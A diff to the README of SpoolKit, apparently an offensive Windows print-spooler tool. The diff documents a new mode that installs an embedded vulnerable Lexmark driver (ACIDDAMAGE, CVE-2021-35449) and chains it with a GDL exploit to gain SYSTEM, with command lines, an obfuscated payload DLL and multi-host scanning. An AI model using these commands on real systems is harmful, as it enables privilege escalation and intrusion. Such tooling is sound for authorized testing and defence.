@@ -36,6 +36,8 @@ spooler state, installed drivers).
 - **Remote triage** — `--scan <cidr>` (SMB/445 reachability).
 - **BYOVD delivery** — `--byovd "\\server\share"` installs a remote printer so the
   spooler pulls a vulnerable driver (Concealed Position style); chain with `--exploit gdl`.
+- **Airgapped BYOVD** — `--install-driver acid` installs the embedded Lexmark driver
+  (ACIDDAMAGE) locally from the binary, no print server or internet needed.
 - **MITM detection** — reads `PackagePointAndPrintOnly`, `PackagePointAndPrintServerList`
   and the approved-server `ListofServers` to flag the DNS-spoofable approved-server list
   (itm4n's "PrintNightmare is not Over Yet").
@@ -57,6 +59,7 @@ SpoolKit.exe --help
   SpoolKit.exe --exploit all --machine --quiet        # script across hosts
   SpoolKit.exe --scan 10.0.0.0/24
   SpoolKit.exe --byovd \\server\share --exploit gdl   # pull + exploit a vulnerable driver
+  SpoolKit.exe --install-driver acid --exploit gdl    # airgapped: embedded driver -> SYSTEM
 ```
 
 Exit codes: `0` = exploitable/exploited, `1` = not exploitable/blocked, `2` = error.
@@ -79,6 +82,8 @@ python3 deploy.py            # or run the compile() steps manually
 SpoolKit.cs          main tool (detection + exploitation + handoff)
 payload/payload.c    native payload DLL (SYSTEM command runner + token duplication)
 Payload.cs           auto-generated at build time (XOR-obfuscated embedded payload)
+Drivers.cs           embedded BYOVD driver resource loader
+drivers/LMUD1o40.cab Lexmark ACIDDAMAGE driver (fetched by deploy.py; embedded as resource)
 deploy.py            build + deploy harness
 e2e_test.py          end-to-end test matrix
 test_matrix.py       detection classification matrix
@@ -103,7 +108,15 @@ so the exploit succeeds as admin regardless.
 - **BYOVD drivers detected**: Lexmark Universal v2 (ACIDDAMAGE / CVE-2021-35449), Canon TR150
   series (RADIANTDAMAGE / CVE-2021-38085), PCL6 Driver for Universal Print (POISONDAMAGE /
   CVE-2019-19363). SLASHINGDAMAGE (CVE-2020-1300) is not detected — it is patched and
-  mechanism-different (CopyFiles-based).
+  mechanism-different (CopyFiles-based). Only the Lexmark driver is embedded/exploitable
+  (`--install-driver` + `--exploit gdl`); Canon/Ricoh are detect-only (DLL-race exploits
+  not implemented).
+- **`--install-driver` requires admin** — it runs `pnputil /add-driver` (the driver store
+  is admin-only). In a true airgapped + non-admin scenario, the vulnerable driver must be
+  pre-installed (or installed via `--byovd` from a print server); the GDL trigger itself
+  works from non-admin on workstations.
+- **Driver licensing** — the embedded Lexmark CAB is a third-party vendor driver
+  (redistributed for authorized security research only, as in `jacob-baines/concealed_position`).
 - **GDL (BYOVD)** is client-side — on a server the `AddPrinter` trigger is access-denied
   for standard users (the `--exploit gdl` trigger; `--byovd` delivery still works from a
   server to pull the driver).
